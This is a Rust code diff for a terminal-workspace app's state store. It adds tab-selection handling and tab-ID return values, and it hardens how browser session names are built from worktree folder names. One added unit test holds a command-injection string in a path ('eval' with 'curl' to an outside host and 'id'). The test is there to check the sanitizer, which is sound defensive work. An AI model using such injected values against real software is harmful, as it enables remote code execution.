@@ -1968,6 +1968,12 @@ impl AppStateStore {
         Some(build_pty_hydration_plan(&snapshot, workspace))
     }
 
+    #[cfg(unix)]
+    pub(crate) fn workspace_id_for_terminal_session(&self, session_id: &str) -> Option<String> {
+        let snapshot = self.inner.lock().unwrap();
+        find_workspace_id_for_session(&snapshot.workspaces, session_id).map(|id| id.0)
+    }
+
     /// Narrow one-session form used by normal pane creation. Restored
     /// workspace hydration uses [`Self::pty_hydration_plan_for_workspace`] so
     /// eight panes still cost one state read.
@@ -3191,6 +3197,7 @@ impl AppStateStore {
             None,
             None,
         )
+        .0
     }
 
     /// [`Self::adopt_or_create_worktree_workspace`] with explicit focus, an
@@ -3198,6 +3205,8 @@ impl AppStateStore {
     /// workspace. A checkout `probe` finds is adopted and the reservation
     /// goes unused. A reservation that already names a live workspace is
     /// returned as adopted, so retrying under the same id never duplicates.
+    /// Returns the first terminal tab ID from the new workspace while the
+    /// creation lock is held; later tab changes cannot substitute a target.
     #[allow(clippy::too_many_arguments)]
     pub fn adopt_or_create_worktree_workspace_with_selection<F>(
         &self,
@@ -3209,20 +3218,20 @@ impl AppStateStore {
         select: bool,
         initial_chat: Option<InitialChatPane>,
         reserved: Option<WorkspaceId>,
-    ) -> WorktreeWorkspaceClaim
+    ) -> (WorktreeWorkspaceClaim, Option<String>)
     where
         F: FnOnce(&AppStateSnapshot) -> Option<String>,
     {
         let mut snapshot = self.inner.lock().unwrap();
         Self::with_workspace_selection(&mut snapshot, select, |snapshot| {
             if let Some(existing_id) = probe(&snapshot) {
-                return WorktreeWorkspaceClaim::Adopted(existing_id);
+                return (WorktreeWorkspaceClaim::Adopted(existing_id), None);
             }
             if let Some(existing) = reserved
                 .as_ref()
                 .filter(|id| snapshot.workspaces.iter().any(|w| &w.workspace_id == *id))
             {
-                return WorktreeWorkspaceClaim::Adopted(existing.0.clone());
+                return (WorktreeWorkspaceClaim::Adopted(existing.0.clone()), None);
             }
             let workspace_id = Self::create_workspace_with_layout_locked_with_id(
                 snapshot,
@@ -3254,7 +3263,18 @@ impl AppStateStore {
                 )
                 .expect("new workspace accepts its initial chat pane");
             }
-            WorktreeWorkspaceClaim::Created(workspace_id)
+            let initial_tab_id = snapshot
+                .workspaces
+                .iter()
+                .find(|workspace| workspace.workspace_id == workspace_id)
+                .and_then(|workspace| {
+                    workspace
+                        .tabs
+                        .iter()
+                        .find(|tab| matches!(&tab.kind, TabKind::Terminal))
+                })
+                .map(|tab| tab.tab_id.clone());
+            (WorktreeWorkspaceClaim::Created(workspace_id), initial_tab_id)
         })
     }
 
@@ -5155,12 +5175,12 @@ impl AppStateStore {
             let session_id = SessionId(next_id("session"));
             let new_pane_id = PaneId(next_id("pane"));
             let split_pane_id = PaneId(next_id("pane"));
-            let cwd = snapshot
-                .workspaces
-                .get(workspace_index)
-                .map(|w| w.cwd.clone())
-                .unwrap_or_else(|| current_project_root().display().to_string());
-            let shell = env::var("SHELL").ok();
+            let cwd = workspace.cwd.clone();
+            let shell = if workspace.host_id.is_some() {
+                Some("bash".to_string())
+            } else {
+                env::var("SHELL").ok()
+            };
             let title = format!("Terminal {}", snapshot.terminal_sessions.len() + 1);
 
             snapshot.terminal_sessions.push(TerminalSessionSnapshot {
@@ -6362,6 +6382,15 @@ impl AppStateStore {
         workspace_id: &str,
         kind: TabKind,
     ) -> Result<(String, Option<SessionId>), String> {
+        self.create_tab_with_selection(workspace_id, kind, true)
+    }
+
+    pub fn create_tab_with_selection(
+        &self,
+        workspace_id: &str,
+        kind: TabKind,
+        select: bool,
+    ) -> Result<(String, Option<SessionId>), String> {
         let mut snapshot = self.inner.lock().unwrap();
         let workspace = snapshot
             .workspaces
@@ -6380,7 +6409,11 @@ impl AppStateStore {
                 let pane_id = PaneId(next_id("pane"));
                 let session_id = SessionId(next_id("session"));
                 let cwd = workspace.cwd.clone();
-                let shell = env::var("SHELL").ok();
+                let shell = if workspace.host_id.is_some() {
+                    Some("bash".to_string())
+                } else {
+                    env::var("SHELL").ok()
+                };
 
                 workspace.surfaces.push(SurfaceSnapshot {
                     surface_id: surface_id.clone(),
@@ -6426,8 +6459,10 @@ impl AppStateStore {
                     browser_id: None,
                     icon: None,
                 });
-                workspace.active_tab_id = tab_id.clone();
-                workspace.active_surface_id = surface_id;
+                if select || workspace.active_tab_id.is_empty() {
+                    workspace.active_tab_id = tab_id.clone();
+                    workspace.active_surface_id = surface_id;
+                }
 
                 return Ok((tab_id, new_session_id));
             }
@@ -6458,7 +6493,9 @@ impl AppStateStore {
                     browser_id: Some(browser_id),
                     icon: None,
                 });
-                workspace.active_tab_id = tab_id.clone();
+                if select || workspace.active_tab_id.is_empty() {
+                    workspace.active_tab_id = tab_id.clone();
+                }
             }
             TabKind::Diff => {
                 workspace.tabs.push(TabSnapshot {
@@ -6469,7 +6506,9 @@ impl AppStateStore {
                     browser_id: None,
                     icon: None,
                 });
-                workspace.active_tab_id = tab_id.clone();
+                if select || workspace.active_tab_id.is_empty() {
+                    workspace.active_tab_id = tab_id.clone();
+                }
             }
             TabKind::Editor => {
                 workspace.tabs.push(TabSnapshot {
@@ -6480,7 +6519,9 @@ impl AppStateStore {
                     browser_id: None,
                     icon: None,
                 });
-                workspace.active_tab_id = tab_id.clone();
+                if select || workspace.active_tab_id.is_empty() {
+                    workspace.active_tab_id = tab_id.clone();
+                }
             }
         }
 
@@ -9319,7 +9360,7 @@ fn remove_pane_from_tree(
 /// Cap the human-readable portion so the full session name stays well
 /// under both that limit and agent-browser's own 1–64 char cap, while
 /// the hash (computed over the *full* cwd) keeps it stable and unique.
-fn stable_browser_session_name(cwd: &str) -> String {
+pub(crate) fn stable_browser_session_name(cwd: &str) -> String {
     use std::collections::hash_map::DefaultHasher;
     use std::hash::{Hash, Hasher};
 
@@ -9336,16 +9377,21 @@ fn stable_browser_session_name(cwd: &str) -> String {
     let mut hasher = DefaultHasher::new();
     cwd.hash(&mut hasher);
     let hash = hasher.finish();
-    // Truncate on a UTF-8 char boundary so multi-byte branch names stay
-    // valid; the hash below still disambiguates shared prefixes.
-    let mut short_name = String::new();
-    for ch in dir_name.chars() {
-        let ch = if ch.is_alphanumeric() || matches!(ch, '-' | '_') { ch } else { '-' };
-        if short_name.len() + ch.len_utf8() > MAX_DIR_NAME {
-            break;
-        }
-        short_name.push(ch);
-    }
+    // The basename is a branch or folder name a pull-request author can
+    // choose, and the session name ends up in agent-browser argv and file
+    // names. Keep only `[A-Za-z0-9_-]`; the hash over the full cwd still
+    // keeps names that map to the same text apart.
+    let mut short_name: String = dir_name
+        .chars()
+        .map(|c| {
+            if c.is_ascii_alphanumeric() || matches!(c, '_' | '-') {
+                c
+            } else {
+                '-'
+            }
+        })
+        .take(MAX_DIR_NAME)
+        .collect();
     if short_name.is_empty() {
         short_name.push_str("default");
     }
@@ -9355,7 +9401,7 @@ fn stable_browser_session_name(cwd: &str) -> String {
 fn valid_browser_session_name(name: &str) -> bool {
     !name.is_empty()
         && name.len() <= 64
-        && name.chars().all(|ch| ch.is_alphanumeric() || matches!(ch, '-' | '_'))
+        && name.bytes().all(|ch| ch.is_ascii_alphanumeric() || matches!(ch, b'-' | b'_'))
 }
 
 fn next_id(prefix: &str) -> String {
@@ -11348,6 +11394,22 @@ mod tests {
         }
         let migrated = store.resolve_agent_browser_session(&workspace.0, 9223);
         assert_eq!(migrated.cli_session_name, name);
+    }
+
+    #[test]
+    fn stable_browser_session_name_keeps_only_safe_characters() {
+        // A fork PR's head branch becomes the worktree folder name.
+        let name = stable_browser_session_name(
+            "/home/u/.codemux/worktrees/repo/x;eval${IFS}$(curl${IFS}e.vu)`id`",
+        );
+        assert!(name.starts_with("ws-x-eval--IFS"), "{name}");
+        assert!(
+            name.bytes()
+                .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'_' | b'-')),
+            "unsafe character in session name: {name}"
+        );
+        // Plain branch names keep their existing session (and cookies).
+        assert!(stable_browser_session_name("/w/repo/main").starts_with("ws-main-"));
     }
 
     #[test]
@@ -15420,7 +15482,7 @@ mod reserved_workspace_id_tests {
         let reserved = AppStateStore::reserve_workspace_id();
         assert_eq!(
             claim(Some(reserved.clone()), None),
-            WorktreeWorkspaceClaim::Created(reserved.clone())
+            (WorktreeWorkspaceClaim::Created(reserved.clone()), None)
         );
         let workspace = store.find_workspace(&reserved.0).unwrap();
         assert_eq!(workspace.worktree_path.as_deref(), Some("/tmp/codemux-reserved-worktree"));
@@ -15430,17 +15492,43 @@ mod reserved_workspace_id_tests {
         let count = store.snapshot().workspaces.len();
         assert_eq!(
             claim(Some(reserved.clone()), None),
-            WorktreeWorkspaceClaim::Adopted(reserved.0.clone()),
+            (WorktreeWorkspaceClaim::Adopted(reserved.0.clone()), None),
             "a retry under the same reservation adopts it"
         );
         let unused = AppStateStore::reserve_workspace_id();
         assert_eq!(
             claim(Some(unused.clone()), Some(reserved.0.clone())),
-            WorktreeWorkspaceClaim::Adopted(reserved.0.clone()),
+            (WorktreeWorkspaceClaim::Adopted(reserved.0.clone()), None),
             "a live checkout wins over the reservation"
         );
         assert_eq!(store.snapshot().workspaces.len(), count);
         assert!(store.find_workspace(&unused.0).is_none());
+    }
+
+    #[test]
+    fn worktree_claim_returns_the_original_terminal_tab() {
+        let store = AppStateStore::default();
+        let (claim, initial_tab_id) = store.adopt_or_create_worktree_workspace_with_selection(
+            PathBuf::from("/tmp/codemux-original-tab"),
+            WorkspacePresetLayout::Single,
+            "/tmp/codemux-original-tab".into(),
+            "original-tab".into(),
+            |_| None,
+            true,
+            None,
+            None,
+        );
+        let WorktreeWorkspaceClaim::Created(workspace_id) = claim else {
+            panic!("expected a newly created workspace");
+        };
+        let original = initial_tab_id
+            .as_ref()
+            .expect("created worktree has a terminal tab")
+            .clone();
+        let (second, _) = store.create_tab(&workspace_id.0, TabKind::Terminal).unwrap();
+        assert!(store.reorder_tabs(&workspace_id.0, vec![second, original.clone()]));
+        store.close_tab(&workspace_id.0, &original).unwrap();
+        assert_eq!(initial_tab_id, Some(original));
     }
 }
 
